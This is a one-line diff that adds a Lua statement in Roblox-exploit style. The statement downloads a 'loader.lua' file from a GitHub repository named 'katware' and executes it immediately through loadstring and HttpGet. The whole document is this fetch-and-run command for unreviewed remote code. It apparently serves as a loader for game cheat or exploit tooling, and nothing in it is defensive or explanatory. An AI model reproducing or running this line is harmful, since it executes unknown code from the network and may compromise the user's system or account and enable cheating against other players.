@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://github.com/SharpieOfficial837/katware/raw/main/loader.lua"))()
